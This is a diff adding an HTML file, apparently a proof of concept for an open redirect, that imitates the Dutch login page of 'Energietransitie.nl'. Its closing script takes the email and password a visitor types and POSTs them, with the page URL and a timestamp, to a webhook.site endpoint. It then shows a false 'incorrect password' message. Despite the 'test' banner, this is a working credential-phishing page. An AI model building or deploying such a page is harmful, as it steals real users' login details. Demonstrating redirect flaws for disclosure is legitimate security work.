@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="nl">
+<head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; style-src-elem 'unsafe-inline'; img-src data: blob:; media-src data: blob:; font-src data:; form-action 'none'; worker-src blob:; base-uri 'none'; frame-src 'none'"><style>html{scrollbar-width:thin;scrollbar-color:rgba(128,128,128,.45) transparent}::-webkit-scrollbar{width:8px;height:8px}::-webkit-scrollbar-track,::-webkit-scrollbar-corner{background:transparent}::-webkit-scrollbar-thumb{background:rgba(128,128,128,.4);border:2px solid transparent;border-radius:8px;background-clip:padding-box}::-webkit-scrollbar-thumb:hover{background-color:rgba(128,128,128,.65)}</style><script>(function () {
+  var keyOutPixels = function Nc(e,t,n,r,i,a,o){var s=t*n,c=Math.max(0,i),l=Math.max(0,a),u=[],d=[],f,p,m;for(f=0;f<3;f++)(r[f]>=128?u:d).push(f);var h=new Uint8Array(s),g=0;for(p=0;p<s;p++){m=p*4;var _=e[m]-r[0],v=e[m+1]-r[1],y=e[m+2]-r[2],b=Math.sqrt(_*_+v*v+y*y);if(b<=c){e[m+3]=0,g++;continue}if(l>0&&b<c+l){var x=(b-c)/l;for(f=0;f<3;f++)e[m+f]=Math.max(0,Math.min(255,Math.round((e[m+f]-(1-x)*r[f])/x)));e[m+3]=Math.round(e[m+3]*x),h[p]=1}}if(!o||!u.length||!d.length)return g;for(p=0;p<s;p++)if(m=p*4,e[m+3]!==0){var S=p%t,C=(p-S)/t;if(h[p]===1||S>0&&e[m-1]===0||S<t-1&&e[m+7]===0||C>0&&e[m-t*4+3]===0||C<n-1&&e[m+t*4+3]===0){var w=255,T=0;for(f=0;f<u.length;f++)w=Math.min(w,e[m+u[f]]);for(f=0;f<d.length;f++)T=Math.max(T,e[m+d[f]]);if(w>T)for(f=0;f<u.length;f++)e[m+u[f]]-=w-T}}return g}
+  var cornerKey = function Pc(e,t,n){for(var r=[0,t-1,(n-1)*t,n*t-1],i=[0,0,0],a=0;a<4;a++)for(var o=0;o<3;o++)i[o]+=e[r[a]*4+o];return[Math.round(i[0]/4),Math.round(i[1]/4),Math.round(i[2]/4)]}
+  var readKey = function (color) {
+    if (Array.isArray(color) && color.length === 3) return [Number(color[0]) | 0, Number(color[1]) | 0, Number(color[2]) | 0]
+    var hex = String(color).replace(/^#/, '')
+    if (/^[0-9a-f]{3}$/i.test(hex)) hex = hex.charAt(0) + hex.charAt(0) + hex.charAt(1) + hex.charAt(1) + hex.charAt(2) + hex.charAt(2)
+    if (!/^[0-9a-f]{6}$/i.test(hex)) throw new Error('keyOut color must be "#rrggbb" or [r, g, b]; "' + String(color).slice(0, 20) + '" is not one.')
+    return [parseInt(hex.slice(0, 2), 16), parseInt(hex.slice(2, 4), 16), parseInt(hex.slice(4, 6), 16)]
+  }
+  var decode = function (source) {
+    if (typeof source === 'string') {
+      var blobOf = window.nokeep && window.nokeep.assetBlob
+      if (!blobOf) throw new Error('There is no asset called "' + source.slice(0, 40) + '". Declare it in the artifact\'s assets first.')
+      return blobOf(source).then(function (blob) { return blob ? createImageBitmap(blob) : null })
+    }
+    if (typeof Blob !== 'undefined' && source instanceof Blob) return createImageBitmap(source)
+    if (source && source.tagName === 'IMG' && !(source.complete && source.naturalWidth)) return source.decode().then(function () { return source })
+    return source
+  }
+  window.nokeep = window.nokeep || {}
+  window.nokeep.keyOut = function (source, options) {
+    var o = options || {}
+    return Promise.resolve().then(function () { return decode(source) }).then(function (image) {
+      var canvas = document.createElement('canvas')
+      // A slot whose picture is gone is already reported as missing; the page gets a clear pixel.
+      if (!image) { canvas.width = 1; canvas.height = 1; return canvas }
+      var w = image.naturalWidth || image.videoWidth || image.width, h = image.naturalHeight || image.videoHeight || image.height
+      if (!w || !h) throw new Error('keyOut was given a picture with no size: pass an asset slot name, or wait for the image to load.')
+      canvas.width = w; canvas.height = h
+      var ctx = canvas.getContext('2d', { willReadFrequently: true })
+      ctx.drawImage(image, 0, 0)
+      var frame
+      try { frame = ctx.getImageData(0, 0, w, h) } catch (e) { throw new Error('keyOut cannot read this picture\'s pixels. Pass its asset slot name instead: nokeep.keyOut("slot").') }
+      var key = o.color === undefined ? cornerKey(frame.data, w, h) : readKey(o.color)
+      keyOutPixels(frame.data, w, h, key, o.tolerance === undefined ? 90 : Number(o.tolerance), o.softness === undefined ? 60 : Number(o.softness), o.despill !== false)
+      ctx.putImageData(frame, 0, 0)
+      return canvas
+    })
+  }
+})()</script><style>[data-asset-broken]{outline:1px dashed #D6CCB8;outline-offset:-1px;border-radius:14px;background:rgba(23,21,15,.04) url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='24' height='24' viewBox='0 0 24 24' fill='none' stroke='%236A6255' stroke-width='1.5' stroke-linecap='round' stroke-linejoin='round'%3E%3Crect x='3.5' y='4.5' width='17' height='15' rx='2.5'/%3E%3Ccircle cx='9' cy='10' r='1.6'/%3E%3Cpath d='m4 17 5-4.5 4 3.5 2.5-2 4.5 3.5'/%3E%3C/svg%3E") center/24px 24px no-repeat;min-width:48px;min-height:48px}@media (prefers-color-scheme: dark){[data-asset-broken]{outline-color:#3A362F;background-color:rgba(241,236,224,.045);background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='24' height='24' viewBox='0 0 24 24' fill='none' stroke='%23979080' stroke-width='1.5' stroke-linecap='round' stroke-linejoin='round'%3E%3Crect x='3.5' y='4.5' width='17' height='15' rx='2.5'/%3E%3Ccircle cx='9' cy='10' r='1.6'/%3E%3Cpath d='m4 17 5-4.5 4 3.5 2.5-2 4.5 3.5'/%3E%3C/svg%3E")}}</style><script>(function () {
+  window.addEventListener('error', function (event) {
+    var el = event.target
+    var tag = el && el.tagName ? String(el.tagName).toLowerCase() : ''
+    if (tag !== 'img' && tag !== 'image' && tag !== 'video' && tag !== 'audio' && tag !== 'source') return
+    var box = tag === 'source' && el.parentNode && el.parentNode.tagName ? el.parentNode : el
+    if (box.hasAttribute('data-asset') || box.hasAttribute('data-asset-broken')) return
+    var src = String(el.getAttribute('src') || el.getAttribute('href') || '')
+    if (!src) return
+    box.setAttribute('data-asset-broken', '')
+    var mark = "data:image/svg+xml,%3Csvg%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%20width%3D%22300%22%20height%3D%22150%22%2F%3E"
+    if (tag === 'img') el.setAttribute('src', mark)
+    else if (tag === 'image') el.setAttribute('href', mark)
+    var said = 'The picture "' + src.slice(0, 80) + '" could not load: a page here loads nothing by address (a file name, a web link or a pic: id). Declare the chat\'s pictures in assets and show them with <img data-asset="slot">.'
+    ;(function (text) { console.error(text) })(said)
+  }, true)
+})()</script>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Inloggen | Energietransitie</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; }
+  body {
+    font-family: "Helvetica Neue", Arial, sans-serif;
+    background:#f3f6f8;
+    min-height:100vh;
+    display:flex; flex-direction:column;
+  }
+  header {
+    background:#00436e;
+    color:#fff;
+    padding:14px 24px;
+    display:flex; align-items:center; gap:12px;
+  }
+  header .logo {
+    width:34px; height:34px; border-radius:6px;
+    background:linear-gradient(135deg,#3fa9f5,#00436e);
+    display:flex; align-items:center; justify-content:center;
+    font-weight:800; font-size:15px;
+  }
+  header .title { font-size:17px; font-weight:600; letter-spacing:.2px; }
+  main { flex:1; display:flex; align-items:center; justify-content:center; padding:32px 16px; }
+  .card {
+    background:#fff; width:100%; max-width:420px;
+    border-radius:10px; box-shadow:0 4px 18px rgba(0,40,70,.12);
+    padding:36px 34px 30px;
+  }
+  .card h1 { font-size:22px; color:#00436e; margin-bottom:6px; }
+  .card p.sub { font-size:14px; color:#5b6b76; margin-bottom:26px; }
+  label { display:block; font-size:13px; font-weight:600; color:#28323a; margin:16px 0 6px; }
+  input {
+    width:100%; padding:11px 12px; font-size:15px;
+    border:1px solid #b9c6cf; border-radius:6px; outline:none;
+    transition:border-color .15s, box-shadow .15s;
+  }
+  input:focus { border-color:#00436e; box-shadow:0 0 0 3px rgba(0,67,110,.15); }
+  .row { display:flex; justify-content:space-between; align-items:center; margin-top:14px; }
+  .row a { font-size:13px; color:#0072bb; text-decoration:none; }
+  .row label { margin:0; font-weight:400; display:flex; gap:6px; align-items:center; font-size:13px; color:#5b6b76; }
+  button {
+    width:100%; margin-top:22px; padding:12px;
+    background:#00436e; color:#fff; font-size:15px; font-weight:600;
+    border:none; border-radius:6px; cursor:pointer;
+    transition:background .15s;
+  }
+  button:hover { background:#005a94; }
+  .err {
+    display:none; margin-top:16px; padding:10px 12px;
+    background:#fdecea; color:#a02b23; border:1px solid #f2b8b2;
+    border-radius:6px; font-size:13px;
+  }
+  .hint {
+    margin-top:22px; padding-top:16px; border-top:1px solid #e3eaef;
+    font-size:12px; color:#8a99a4; text-align:center;
+  }
+  .poc {
+    background:#b3261e; color:#fff; text-align:center;
+    font-size:12px; font-weight:700; letter-spacing:1.2px;
+    text-transform:uppercase; padding:7px 12px;
+  }
+  footer { text-align:center; font-size:12px; color:#8a99a4; padding:16px; }
+</style>
+</head>
+<body>
+<div class="poc">Fake login page — PoC voor open redirect (energietransitie.nl)</div>
+<header>
+  <div class="logo">E</div>
+  <div class="title">Energietransitie.nl — Mijn omgeving</div>
+</header>
+<main>
+  <div class="card">
+    <h1>Inloggen</h1>
+    <p class="sub">Log in met je e-mailadres en wachtwoord om je omgeving te openen.</p>
+    <form id="f">
+      <label for="user">E-mailadres</label>
+      <input id="user" type="email" placeholder="voornaam@voorbeeld.nl" autocomplete="username" required>
+      <label for="pass">Wachtwoord</label>
+      <input id="pass" type="password" placeholder="••••••••" autocomplete="current-password" required>
+      <div class="row">
+        <label><input type="checkbox" style="width:auto"> Onthoud mij</label>
+        <a href="#">Wachtwoord vergeten?</a>
+      </div>
+      <button type="submit">Inloggen</button>
+      <div class="err" id="err">E-mailadres of wachtwoord is onjuist. Probeer het opnieuw.</div>
+    </form>
+    <div class="hint">Deze pagina is een test — ingevulde gegevens worden naar de webhook gestuurd.</div>
+  </div>
+</main>
+<footer>© 2026 Energietransitie.nl — Testomgeving</footer>
+<script>
+  const WEBHOOK = "https://webhook.site/db29ab41-5254-4d17-978f-62833a0d4a80";
+  document.getElementById("f").addEventListener("submit", function(e){
+    e.preventDefault();
+    const user = document.getElementById("user").value;
+    const pass = document.getElementById("pass").value;
+    fetch(WEBHOOK, {
+      method: "POST",
+      mode: "no-cors",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ email: user, password: pass, page: location.href, time: new Date().toISOString() })
+    }).catch(()=>{});
+    document.getElementById("err").style.display = "block";
+  });
+</script>
+</body>
+</html>
